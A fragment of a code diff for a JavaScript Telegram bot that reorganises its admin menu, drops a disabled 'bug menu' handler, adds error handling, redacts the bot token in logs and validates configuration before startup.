+                    `║  ├─ /listgc\n` +
                     `╠══════════════════════════════╣\n` +
                     `║ ${E.think} 𝗧𝗢𝗞𝗘𝗡 𝗠𝗔𝗡𝗔𝗚𝗘𝗠𝗘𝗡𝗧\n` +
                     `║  ├─ /addtoken token\n` +
                     `║  ├─ /deltoken token\n` +
                     `║  ├─ /mytoken\n` +
                     `╠══════════════════════════════╣\n` +
-                    `║ ${E.star} 𝗣𝗥𝗘𝗠𝗜𝗨𝗠 𝗠𝗔𝗡𝗔𝗚𝗘𝗠𝗘𝗡𝗧\n` +
-                    `║  ├─ /addprem ID\n` +
-                    `║  ├─ /delprem ID\n` +
-                    `║  ├─ /listprem\n` +
+                    `║ ${E.star} 𝗣𝗥𝗘𝗠𝗜𝗨𝗠 / 𝗥𝗘𝗦𝗘𝗟𝗟𝗘𝗥\n` +
+                    `║  ├─ /addprem ID  ├─ /delprem ID\n` +
+                    `║  ├─ /listprem  ├─ /addresell ID\n` +
+                    `║  ├─ /delresell ID  ├─ /listresell\n` +
                     `╠══════════════════════════════╣\n` +
-                    `║ ${E.chart} 𝗥𝗘𝗦𝗘𝗟𝗟𝗘𝗥 𝗠𝗔𝗡𝗔𝗚𝗘𝗠𝗘𝗡𝗧\n` +
-                    `║  ├─ /addresell ID\n` +
-                    `║  ├─ /delresell ID\n` +
-                    `║  ├─ /listresell\n` +
-                    `╠══════════════════════════════╣\n` +
-                    `║ ${E.skull} 𝗢𝗧𝗛𝗘𝗥 𝗖𝗢𝗠𝗠𝗔𝗡𝗗𝗦\n` +
-                    `║  ├─ /listuser\n` +
-                    `║  ├─ /state 0 | 1\n` +
+                    `║ ${E.skull} 𝗢𝗪𝗡𝗘𝗥\n` +
+                    `║  ├─ /listuser  ├─ /state 0 | 1\n` +
                     `╚══════════════════════════════╝</blockquote>`;
-                S7edit(miscText, { chat_id: chatId, message_id: messageId, parse_mode: 'HTML', ...Lovesbutton });
-            }
-
-            if (data === 'bug_menu') {
-                S7edit(`${E.cross} <b>Unavailable:</b> abuse features are disabled.`,
-                    { chat_id: chatId, message_id: messageId, parse_mode: 'HTML', ...Lovesbutton });
+                    await editMenu(miscText);
+                }
+            } catch (err) {
+                log('error', 'CALLBACK', err.message);
+                await S7.answerCallbackQuery(query.id, { text: 'Could not complete that action.', show_alert: true })
+                    .catch(sendError => log('error', 'CALLBACK', sendError.message));
             }
         });
 
 
     } catch (err) {
-        log('error', 'STARTUP', `Could not start bot with token: ${token.substring(0, 10)}...`);
+        log('error', 'STARTUP', `Could not start bot: ${redactToken(err.message, token)}`);
     }
 }
 
 // ══════════════════════════════════════════════
 //  START BOTS
 // ══════════════════════════════════════════════
-if (config.mainToken) {
-    startSYloveBot(config.mainToken);
+if (!config.mainToken) {
+    log('error', null, 'TELEGRAM_BOT_TOKEN is not set. Copy .env.example to .env and set your values.');
+} else if (!/^\d+$/.test(config.adminId)) {
+    log('error', null, 'ADMIN_TELEGRAM_ID must contain your numeric Telegram user ID.');
+} else if (!/^\d+:[A-Za-z0-9_-]+$/.test(config.mainToken)) {
+    log('error', null, 'TELEGRAM_BOT_TOKEN has an invalid format. Create a new token with BotFather.');
 } else {
-    log('error', null, 'TELEGRAM_BOT_TOKEN is not set. Bot startup skipped.');
+    startSYloveBot(config.mainToken);
 }
